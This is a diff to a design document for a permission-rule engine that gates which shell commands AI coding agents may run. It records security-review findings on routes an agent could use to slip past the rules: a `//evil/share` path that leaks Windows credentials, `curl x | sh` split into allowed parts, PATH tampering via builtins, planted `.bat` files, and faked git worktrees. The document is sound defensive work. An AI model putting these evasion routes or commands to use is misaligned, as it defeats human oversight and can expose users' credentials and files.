@@ -118,7 +118,7 @@ With `Shell::PowerShell` **and** a Windows session, a `\` may stand in a word af
 | `a\;b`, `a\"b"` | PowerShell divides at the `;` into `a\` and `b`, and the `"` opens a text | the division and the quotes are read as if the `\` were a letter |
 | `"C:\a b\" x` | PowerShell 7 passes `C:\a b\` and `x`. 5.1 builds the command line without doubling the last `\`, so the program sees one argument, `C:\a b" x` *(documented as `Legacy` passing, not run)*. 7 does the same for `.bat` and `.cmd` files | a **quoted** word that ends in `\` isn't simple |
 | `C:\a\ x`, bare | no quotes are added to it, so nothing is joined | simple |
-| `\\server\share`, `\\?\C:\a`, `\\.\pipe\a`, `--to=\\server\a`, `\/server/a`, `/\server\a` | `?` is refused already. A share makes Windows log on to a server that the agent names, and it may stand after a sign, or with either divider | a `\` right beside another `\` or a `/` isn't taken, wherever it stands in a word. None was captured. (`//server/a` has no `\` and is simple today) |
+| `\\server\share`, `\\?\C:\a`, `\\.\pipe\a`, `--to=\\server\a`, `\/server/a`, `/\server\a` | `?` is refused already. A share makes Windows log on to a server that the agent names, and it may stand after a sign, or with either divider | two dividers side by side aren't simple in any shell on Windows, as below |
 | `sub\x` as the program | PowerShell looks for the module `sub` | no `\` in the first word |
 | `\"` in the text as sent | It belongs to Codex's quoting, which is undone first | decision 2's comparison settles it |
 | PowerShell on Linux | its own commands read `a\b` as `a/b`, and programs get `a\b` | Windows sessions only |
@@ -145,6 +145,15 @@ With `Shell::Bash` **and** a Windows session, a `\` may stand in a word in **dou
 | On Linux | `"a\b"` is a name with a `\` in it | Windows sessions only |
 
 In `Unknown` nobody knows, so there every `\` stays refused.
+
+#### Two dividers side by side, on Windows
+
+`Get-Content //evil/share/x` has no `\`, was simple, and makes Windows sign in to `evil` with the user's credentials *(not run)*. For Claude a rule `runs("Get-Content")` allowed it before this change, and taking Codex's wrapper off allowed it for Codex too (the security review). So **on a Windows host, in every shell, a word with two dividers side by side, in any mix of `/` and `\`, isn't simple**, wherever they stand: `//evil/x`, `//evil\x`, `-Path://evil/x`, and `a//b`. This takes away something that a rule allowed for Claude, which is meant.
+
+- **A URL stays simple.** The `//` right after a scheme doesn't count. A scheme is two ASCII letters or more and a `:`, and starts the word or follows a `=` (`https://a`, `--url=https://a`). One letter is a drive, and `-Path:` doesn't start with a letter.
+- **`file:` is no scheme here**, since `file://evil/x` names another computer's share.
+- **What it costs:** `cmd //c dir`, Git Bash's way to write a switch for a Windows program (1 of the 88 captured commands, in no permission request), and a URL in the middle of a quoted text (`git commit -m "see https://a"`) wait for a person on Windows.
+- **On Linux** `//a` is a path of this host, and nothing changes. A rule's own words may have two dividers, since a rule is read before its host is known.
 
 #### What looks inside words
 
@@ -227,7 +236,7 @@ The second reading stays when the shell is known to be PowerShell or bash. No ca
 **Words that refuse a part**, in any case of letters. `cmd` ends the name of a command of its own at a sign, and takes an `@` before it: `@set x`, `set/p x`, `cd..`. So a first word counts by itself, by what is before its first sign, and by what is after its last `/` without the end of a program's name (`subst.exe`), each without an `@` at the start.
 
 - *A shell's language* (bash, zsh, fish, PowerShell's `about_Reserved_Words`, and `cmd`), as the first word: `if then else elif elseif fi case esac for foreach select while until do done in function time coproc repeat noglob nocorrect and or not begin process end clean switch try catch finally trap return exit throw break continue param dynamicparam filter class enum data using workflow parallel sequence inlinescript configuration rem goto call`, and a `-` alone, which is a word of zsh's.
-- *What changes the shell for later parts*, as the first word of any part **but the last**: `. source eval exec builtin command export alias unalias abbr set unset setenv unsetenv setopt unsetopt shopt enable disable emulate zmodload autoload typeset declare local readonly integer float read mapfile readarray vared let hash rehash umask ulimit prompt path doskey setlocal endlocal subst assoc ftype pathext getopts wait sched private nameref limit unlimit zparseopts getln functions unfunction unhash fish_add_path __fish_macos_set_env`, and PowerShell's `Enter-PSHostProcess Remove-Alias Set-Alias sal New-Alias nal Import-Alias ipal Set-Variable sv New-Variable nv Set-Item si Import-Module ipmo New-Module nmo Remove-Module rmo Import-PSSession ipsn Enter-PSSession etsn New-PSDrive ndr mount Add-Type Update-TypeData Invoke-Expression iex`. `printf` and `print` count when an argument starts with `-v`, which sets a variable (run in bash: `printf -v PATH …`). `getopts a PATH -a` makes the `PATH` the directory `a` in bash, zsh, and dash (run). The words after `pathext` were found by going through every builtin that bash, zsh, fish, and PowerShell 7 list.
+- *What changes the shell for later parts*, as the first word of any part **but the last**: `. source eval exec builtin command export alias unalias abbr set unset setenv unsetenv setopt unsetopt shopt enable disable emulate zmodload autoload typeset declare local readonly integer float read mapfile readarray vared let hash rehash umask ulimit prompt path doskey setlocal endlocal subst assoc ftype pathext getopts wait sched private nameref limit unlimit zparseopts getln functions unfunction unhash fish_add_path __fish_macos_set_env shift zformat zstyle zregexparse strftime zstat zselect zgetattr pcre_match sysopen sysread sysseek syswrite compgen`, and PowerShell's `Enter-PSHostProcess Remove-Alias Set-Alias sal New-Alias nal Import-Alias ipal Set-Variable sv New-Variable nv Set-Item si Import-Module ipmo New-Module nmo Remove-Module rmo Import-PSSession ipsn Enter-PSSession etsn New-PSDrive ndr mount Add-Type Update-TypeData Invoke-Expression iex`. `printf` and `print` count when an option has a `v` in it, which sets a variable (run: `printf -v PATH …` in bash, and `print -rv PATH …` in zsh). `test` and `[` count with a `-t`: zsh takes the word after it for a sum, and `test -t PATH=3` sets the `PATH` (run). `shift PATH=3` does the same there (run). `getopts a PATH -a` makes the `PATH` the directory `a` in bash, zsh, and dash (run). The words from `getopts` to `__fish_macos_set_env` came from a walk through every builtin that bash, zsh, fish, and PowerShell 7 list. That walk missed some: the security review found `test -t`, `print -rv`, `zformat`, and `compgen -V`, and a second look at zsh's builtins and modules, each run with `x=3` or `x` for an argument, found `shift` and the rest after it.
 - *A variable set:* a first word with `=` in it, as in `PATH=./x`, in any part.
 - *PowerShell's other drives:* any word with `env:`, `function:`, `alias:`, `variable:`, or `::` in it, in any part but the last. `Set-Content function:cargo x` makes a function that the next part runs.
 
@@ -271,7 +280,9 @@ At least one rule takes part by construction: a free `cd` has a part after it, a
 
 New is what `runs` says for the whole text of a divided command: Yes when it is Yes for any part, No when it is plainly No for every part, and in doubt otherwise. So `deny runs("git push")` no longer leaves `cargo test && git status` in doubt, and denies `cd x && git push`. It is the answer of the function that changes, not of the rule: `contains("cd /etc") and runs("rm")` still matches `cd /etc && rm x`, which trying the parts alone would miss. A compound command that isn't divided is in doubt, as today.
 
-**The budget** of 200,000 steps is one for the request. Running out in a `deny` or an `ask` is a failure, so a person is asked. The texts bound the work: 16 parts, two readings, and 8 KiB.
+**The budget** of 200,000 steps is one for all the rules of the request. Running out in a `deny` or an `ask` is a failure, so a person is asked.
+
+**What no step pays for** is the look for Brindle's own files, which is done once as the request is read, whatever the rules are. It reads each part from each directory that the command may go to (decision 7), so the bounds on the text (16 parts, two readings, and 8 KiB) aren't enough by themselves. At most 8 directories are looked at, and with more the files are in doubt. It was 64, and then one command of 8 KiB held the core's thread for 0.18 to 0.44 s in a release build. The same commands take 1.7 to 3.9 ms now. The slowest found with 8 directories or fewer takes 74 ms: three `cd`s, in a session 40 directories deep, with another command in the call before it.
 
 **Every way in which a rule that exists now allows more:**
 
@@ -279,6 +290,7 @@ New is what `runs` says for the whole text of a divided command: Yes when it is 
 | --- | --- |
 | `runs("x")`, `startswith`, `contains`, `.kind == "execute"`, `true` | each part that it would allow alone |
 | `runs("rm") \| not`, `mentions("rm") \| not`, `.command != "rm"`, `length < 20` | each part, one by one. The part with `rm` still fails |
+| `contains("\| sh") \| not`, `(contains("secret") and contains("curl")) \| not`, `length < 20` | **what the whole wouldn't pass**: no part of `curl x \| sh` has `\| sh` in it. The linter warns of these (decision 12) |
 | `.command == "ls"` | the part `ls`, but not after a `\|` |
 | Any of these | Codex's commands on Windows |
 | `.title`, `.rawInput`, in any form (`== null`, `//`) | nothing |
@@ -308,11 +320,35 @@ When `DIR` is the session's directory and the request names no other, `.director
 
 After any other `cd`, `chdir`, `pushd`, `popd`, `Set-Location`, `sl`, `Push-Location`, or `Pop-Location`, after fish's `cdh`, `prevd`, and `nextd`, in `cmd`'s forms too (`cd..`, `cd/d`), after a drive alone (`D:`), and beside one in the same pipe, the directory is `Unknown`. For an `allow` rule a look at `.directory` then has no answer, and `runs` is in doubt where it would be Yes. For a part that is plainly another command it stays No, as it is today for one in another directory. *Missing isn't enough* here either: the editor's own rule for an exact command has `.directory == null`, and would have allowed `cd /etc && make` beside `runs("cd")`. A rule for the `cd` and one that doesn't go by the directory can still allow all of it, as decision 1 of the proposal says.
 
-For a `deny` and an `ask`, a `cd` takes nothing away: each part is tried in the request's own directory too, whatever `RunsIn` says. So `deny runs("rm")` denies `cd /etc && rm x`, where a doubt about the directory would only ask. Where the directory is `Unknown`, each part is tried that way as well, and a look at `.directory` is in doubt: `deny .directory == "/etc"` asks about `cd /etc && make`.
+For a `deny` and an `ask`, each part is tried in the request's own directory too, whatever `RunsIn` says. So `deny runs("rm")` denies `cd /etc && rm x`, where a doubt about the directory would only ask. Where the directory is `Unknown`, each part is tried that way as well, and a look at `.directory` is in doubt: `deny .directory == "/etc"` asks about `cd /etc && make`.
+
+**A `cd` does take a path apart**, and what is left of it may pass a `deny` that the whole path wouldn't. Before this change a person was asked about every such command, so two things bring the path back (the security review):
+
+- *A directory is plain for rules.* `.directory` and `.cwd` have no divider at the end and none twice, so `deny .directory == "/w/secret"` finds `cd /w/secret/ && ls` and `cd /w//secret && ls`. It is the same for the directory that a request names itself: no captured request has one in another form, and Codex's `/w/secret/` would pass the rule too. Both fields are plain, so `.directory == .cwd` goes on holding. `.rawInput.cwd` stays as the agent wrote it. A root keeps its divider, and a share its first two. A rule that writes the divider at the end itself matches no directory, which the document says.
+- *`mentions` sees relative paths from where they are read.* A `deny mentions("config/prod.env")` finds `cd /w/config && cat prod.env`. Each word of a simple command, or of a part, that may be a relative path (also in a list, after a `=`, and right after an option's letters) is joined to the directory that it runs in, with `.` and `..` taken off. The rule's word has to reach from the directory into the path. What stands in the directory alone isn't said by the command, or a rule about `rm` would match everything that runs in `/w/rm-tools`. So only a word with a divider in it can be found this way.
+
+| `mentions` of | In | With | |
+| --- | --- | --- | --- |
+| `config/prod.env` | `/w/config`, by a `cd` or by the request | `cat prod.env`, `cat ./prod.env`, `x --file=prod.env` | found |
+| `config/` | the same | `cat prod.env` | found: any file there is one of it |
+| `w/config` | the same | `cat prod.env` | not found: the directory alone. `rm -r .` is found |
+| `config/prod.env` | the session's own directory, `/w/config` | `cat prod.env` | found |
+| `config/` | the same | `git status`, `cat prod.env` | not found, or the rule would be about all that the session does |
+| `/etc` | `/w` | `ls etc` | not found: that `/` isn't the root |
+| `config/prod.env` | a directory that isn't known | `cat prod.env` | in doubt: an end of the word is how the path starts |
+| `config/prod.env` | the same | `cat x`, `git status` | not found |
+| `config/` | the same | `cat x` | in doubt |
+| `config` | the same | anything | not found |
+
+An `allow` rule that goes by `mentions(…) | not` gets no answer where this look finds the word or is in doubt, as it does where only the other divider finds it.
+
+What is still passed: `==` compares as written (decision 4), so a directory in other letters or with the other divider on Windows, or one with a `.` in it that the request names, isn't the one that the rule says.
 
 **A command's own directory** (the user, 2027-01-01): `runs` takes a `.directory` for the session's when it is at or below a worktree, by the same test as `cd`: no hidden name below the worktree. Codex names it beside the command, and never writes `cd`. A hidden name below the session's own directory still counts, as today.
 
-**Brindle's own files** are looked for in each part from every directory that any `cd` of the command leads to, one after another (`cd /home && cd u`), whether the `cd` is before the part or after it. That is more than can happen, and needs no order. A `cd` alone goes home, which `own.rs` reads as `~`. One whose argument is no path (`cd -`, `popd`, `pushd` alone, `D:`, `-Path:x`) leads to a place that isn't known. That counts as Brindle's, so a person is asked, unless it is the last part, after which nothing runs. So do more than 64 directories. This closes the gap that `own.rs` names (`cd ~ && rm -r .config`) for every command that can be divided.
+**Brindle's own files** are looked for in each part from every directory that any `cd` of the command leads to, one after another (`cd /home && cd u`), whether the `cd` is before the part or after it. That is more than can happen, and needs no order. The last part's `cd` leads nowhere, since nothing runs after it. A `cd` alone goes home, which `own.rs` reads as `~`. One whose argument is no path (`cd -`, `popd`, `pushd` alone, `D:`, `-Path:x`) leads to a place that isn't known. That counts as Brindle's, so a person is asked. So do more than 8 directories, which four `cd`s to relative places make (decision 6).
+
+*A path that stands alone* is a move for this check too: a first word with a divider in it and no other word. fish goes to such a directory, so `/home/u/.config/a && rm -r ../brindle` reached the files (run). Mostly it is a program, and it stays one everywhere else: `./check.sh && make` needs its two rules and no more. Four different scripts by relative paths before another part are more than 8 places, and wait for a person. This closes the gap that `own.rs` names (`cd ~ && rm -r .config`) for every command that can be divided.
 
 **The worktrees.** `brindle-rules` takes them as values: `Facts.worktrees: Vec<String>`. The server reads them.
 
@@ -322,12 +358,13 @@ For a `deny` and an `ask`, a `cd` takes nothing away: each part is tried in the 
 2. If it is a **directory**, that is the repository's, `C`, and the directory it is in is the main checkout.
 3. If it is a **file** with `gitdir: G`, then `G/commondir` names the repository's directory `C`. `G` has to be `C/worktrees/NAME`, and `G/gitdir` has to name that same `.git` file. Else there are no worktrees. The main checkout is the directory of `C` when `C` is called `.git`.
 4. `C/HEAD` has to be a file with `ref: refs/…` or a commit's id, as Git asks too. Else `mkdir /home/u/.git` would make `/home/u` a main checkout.
-5. For each `C/worktrees/NAME/gitdir`, at most 64: it names `W/.git`, and that has to be a file whose `gitdir:` is `C/worktrees/NAME`. Then `W` counts.
+5. For each `C/worktrees/NAME/gitdir`, at most 64: it names `W/.git`, and that has to be a file whose `gitdir:` is `C/worktrees/NAME`. Then `W` counts, unless the main checkout is in it ("Faking one", below).
 
 *How it is read.* This is stricter than the first draft, which took two names for one when the disk resolves them to one place:
 
-- **No link is followed**, in any part of a path, the session's own directory included. With links followed, an agent makes `.git/worktrees/x` a link to another repository's real entry. Then that one's two sides name each other, and its worktree counts, with nothing written outside the project. The same goes for a link at `.git`, at `worktrees`, and at `gitdir`.
-- **Names are compared as texts**, after `.` and `..` are taken off them, and on Windows without the case of ASCII letters. Since no name on the way may be a link, that is where the disk goes too. What is compared is what was opened, and what the rules get. Nothing can be put between a check and a read.
+- **No link is followed** to a file or a directory that is opened, in any part of its path, the session's own directory included. The list of names in `C/worktrees` is the one thing read by a path (below). With links followed, an agent makes `.git/worktrees/x` a link to another repository's real entry. Then that one's two sides name each other, and its worktree counts, with nothing written outside the project. The same goes for a link at `.git`, at `worktrees`, and at `gitdir`.
+- **Names are compared as texts**, after `.` and `..` are taken off them, and on Windows without the case of ASCII letters. Since no name on the way may be a link, that is where the disk goes too. What is compared is what was opened, and what the rules get. Nothing can be put between a check of a file and its read, which go by one handle.
+- **The names in `C/worktrees` are listed by its path**, right after it was looked at. That is the one place where a link could be put in between. Its names would then be another directory's, and each of them is opened with no link followed, so none counts that wouldn't. On Windows a link to a share would sign in there *(not run)*. Only a program of the agent's that runs at that moment can put one, and it can go to the share by itself. Listing through the handle would take unsafe code of its own on each platform, so a comment says this instead.
 - **Only files of this user** are read, on Windows or of Administrators, as Git itself asks (`safe.directory`). In a directory that all may write (`/tmp`, `C:\`), somebody else could make a repository around the session's.
 - **No other computer is looked at.** A path starts at `/` or at a drive's letter. Looking at a `\\host\share` that the agent wrote would sign in there. `follow_links` refuses a network drive.
 
@@ -355,9 +392,11 @@ Checked with Git 2.53: its files have these forms. It writes real paths with no 
 What an agent can still do needs a write outside the project, and so a rule, a person, or the agent's own settings that allow one:
 
 - *Write `W/.git` itself.* It may write in `W` then.
-- *Have Git write it.* `git worktree add DIR` does, which is what it is for. **`git worktree repair` does too** (run, Git 2.53): it writes a `.git` file into every directory that an entry names, also one that had none. So an agent that writes an entry for `/home/u/notes`, and then runs that harmless-looking command by a rule such as `runs("git worktree")` or with a person's yes, makes `/home/u/notes` a worktree. Nothing in the files tells it from a real one.
+- *Have Git write it.* `git worktree add DIR` does, which is what it is for. **`git worktree repair` does too** (run, Git 2.53): it writes a `.git` file into every directory that an entry names, also one that had none. So an agent that writes an entry for `/home/u/notes`, and then runs that harmless-looking command by a rule such as `runs("git worktree")` or with a person's yes, makes `/home/u/notes` a worktree. Nothing in the files tells it from a real one. `git init --separate-git-dir=/w/.git/worktrees/x DIR` writes the same file (run by the security review).
 
-Such a directory gains the agent a `cd` and nothing else: each part that runs there still needs its rule, and Brindle's own files stay a person's. A rule for `git worktree`, or for all of `git`, lets the agent choose where its other rules count, and `docs/permission-rules.md` is to say so (decision 12).
+**None is taken that the repository's main checkout is in.** Hardly anybody has one there, and a made-up one is the worst case: with one `.git` file in `/home/u`, every project below it would count. It is the main checkout that is compared, and not the session's directory: a session in `/v/fix/.claude/worktrees/b` has the true worktree `/v/fix` around it. A bare repository has no main checkout, so nothing is refused there, and a directory beside the project can still be made one.
+
+Such a directory gains the agent more than a `cd`. Each part that runs there still needs its rule, and Brindle's own files stay a person's, but the directory decides what some of those parts do: `cargo test` runs the `build.rs` that is there, and `git status` a program that the `config` of a repository there names. That isn't only so for a worktree. A directory that the agent made up inside the project, as a bare repository with no hidden name on the way, does the same by `cd /w/evil && git status` (finding 1 of the security review; what comes of it is open). A rule for `git worktree` or `git init` lets the agent choose where its other rules count, and `docs/permission-rules.md` is to say so (decision 12).
 
 Inside the project an agent can make a directory with a hidden name on the way count, such as `/w/.git/hooks`. It writes there anyway.
 
@@ -384,7 +423,7 @@ After a `|` only, as the part's first word exactly, with nothing but these:
 
 `N` is 1 to 9 digits. A last `2>&1` is taken. A number alone is **a file's name**: `tail 20` and `wc -l 5` look for files called `20` and `5` (checked), so a bare number counts only right after `-n` or `-c`. Not taken: `tail +5`, which is a file in newer versions; `-f`, `-F`, `--follow`, and `--pid`, which never end; and `--files0-from`, which reads files.
 
-A `head.bat` in the project could be run by `cmd`, which looks in the current directory first. The same is so for the `cargo` of a rule (README, "What isn't protected"), and the part before the `|` always has one. So this gains an agent nothing that the rule hadn't given it. It is added to that text.
+**Not in an unknown shell on Windows.** Windows has none of the three, and `cmd` looks in the current directory first *(not run)*, so `cargo test | head -5` may run a `head.bat` that an allowed edit wrote. Beside a rule by a bare name that is nothing new: the agent could write a `cargo.bat` (README, "What isn't protected"). It is beside one that names its program by its whole path. So there the three need a rule as any command does. PowerShell and bash don't look in the current directory. In the captures this is every agent but Claude and Codex on Windows.
 
 ### 9. The outcome, the log, and the protocol
 
@@ -434,8 +473,10 @@ A `cd` that isn't free, and any program outside today's two lists, leave the fir
 
 - `DenyWithRuns` says today that "`cd x && rm …` is asked about and not denied", which isn't true any more. New: "Use `mentions`, or `env rm …` is asked about and not denied". The test of what a warning advises follows.
 - New, for an `allow` that reads `.rawInput` and names a command by it: no warning. It matches nothing of a joined command, which is the safe side, and the document says it.
+- New, `LostInParts`, for an `allow` that goes by what isn't in the command's text, or by its length: "A joined command is tried part by part, so `a | sh` passes a test that `| sh` isn't in it. Name what is allowed with `runs`". It is for `contains`, `startswith`, `endswith`, and `==` that must be false, `!=`, two tests of the command that must not hold together, and `length`. It isn't for `mentions("rm") | not`, since a word is in the whole only if it is in a part, nor for a test beside a `runs` that must hold with it: there each part has to be that command, and Brindle suggests such rules itself (decision 11).
 - `NotRuns`, `PartOfACommand`, `AnyDirectory`, and `Everything` stay true, and keep their words.
-- `docs/permission-rules.md`: how a joined command is decided, with what isn't divided; `runs` for paths and parts; `mentions` and `\`; `.command`, `.directory`, `.title`, and `.rawInput` for a part; Codex's row in "What each agent sends"; what `==` compares; `head`, `tail`, and `wc`; the worktrees, that a rule for `git worktree` or for all of `git` lets the agent make others (decision 7), and that a shell may keep the directory of a `cd` for later calls; and the limits of 16 parts and 8 KiB. An example: `cargo test 2>&1 | tail -20` with `runs("cargo test")`.
+- `docs/permission-rules.md`: how a joined command is decided, with what isn't divided; `runs` for paths and parts; `mentions` and `\`; `.command`, `.directory`, `.title`, and `.rawInput` for a part; Codex's row in "What each agent sends"; what `==` compares; `head`, `tail`, and `wc`, and where they need a rule (decision 8); the worktrees, that a rule for `git worktree` or `git init` lets the agent make others, by `git worktree add`, `git worktree repair`, and `git init --separate-git-dir` (decision 7), and that a shell may keep the directory of a `cd` for later calls; and the limits of 16 parts, 8 KiB, and 8 directories.
+- The same document, after the security review: `.directory` and `.cwd` have no divider at the end and none twice, and a rule has to write them so; `mentions` of a path finds it after a `cd` too; on Windows, `//` outside a URL is no simple command; the new warning; and that **a rule by the command's text alone** (`.command == "cargo test"`, or `startswith`) **allows a part in a directory that isn't known**, as after `cd /tmp/x &&` beside `runs("cd")`, while `runs` and a rule with `.directory` don't. And an example: `cargo test 2>&1 | tail -20` with `runs("cargo test")`.
 - README, "What isn't protected": two programs that are each allowed may do together what neither does alone (`curl … | sh` with a rule for each), the lists of decision 5 aren't whole, and `head` as above.
 
 ## Layers
@@ -445,6 +486,7 @@ A `cd` that isn't free, and any program outside today's two lists, leave the fir
 | The division, free parts | pure, shared | `rules/src/parts.rs`, new |
 | `Shell`, Codex's wrapper, the join | pure, shared | `rules/src/shell.rs`, new |
 | Words with `\`, `runs`, `mentions`, one form for paths | pure, shared | `rules/src/{command, path, run}.rs` |
+| `mentions` of a path through its directory | pure, shared | `rules/src/relative.rs`, new |
 | The request's texts and parts, own files, `decide`, `suggest`, `lint` | pure, shared | `rules/src/{request, own, decide, suggest, lint}.rs` |
 | `RuledBy` | shared, wire | `brindle-transcript` |
 | `RuleTried.command`, `RuleAllows::Parts` | wire | `brindle-remote-protocol` |
@@ -479,9 +521,9 @@ The rules this rests on: `fcis R1`–`R3` (pure decisions, time and files given 
 - **[On Linux, codex-acp hides which shell runs a command]** It takes `/any/path/bash -lc` off before it asks, and the model can name that path. So a simple command may already be read by a program the agent wrote. That is so today, and this change neither widens nor closes it. Brindle can't see it from the request.
 - **[Claude's `toolName` changes its meaning]** → its names are pinned in `known.rs`, and a wrong one could at most let a `\` into a word.
 - **[Claude's shell keeps its directory between calls]** After an allowed `cd /w/sub && ls`, a later `make` may run in `/w/sub`, and its request doesn't say so. So a rule with `.directory == null` and `.cwd == "/w"` holds for the project and its worktrees, and not for `/w` alone. The same was so after a `cd` that a person allowed. `docs/permission-rules.md` says it (decision 12).
-- **[fish takes a directory's name for a `cd`]** (run: `fish -c '/usr && pwd'`; bash and zsh don't when they run a text.) A rule would have to allow the directory as a command, as `runs("rm") | not` does. A first word that ends in `/` or `..` leaves the directory `Unknown`. A plain `/usr` can't be told from a program.
+- **[fish takes a directory's name for a `cd`]** (run: `fish -c '/usr && pwd'`; bash and zsh don't when they run a text.) A rule would have to allow the directory as a command, as `runs("rm") | not` does. A first word that ends in `/` or `..` leaves the directory `Unknown`. A plain `/usr` can't be told from a program, so for rules the parts after it count as run where they were. For Brindle's own files it is taken for a move (decision 7).
 - **[A list of worktrees is a moment old]** → what is in it was named by both sides, and a directory that isn't there makes the `cd` fail.
-- **[More texts to try cost more steps]** → bounds on the parts and the text, and running out asks a person.
+- **[More texts to try cost more steps]** → bounds on the parts, the text, and the directories, and running out asks a person.
 
 ## Migration Plan
 
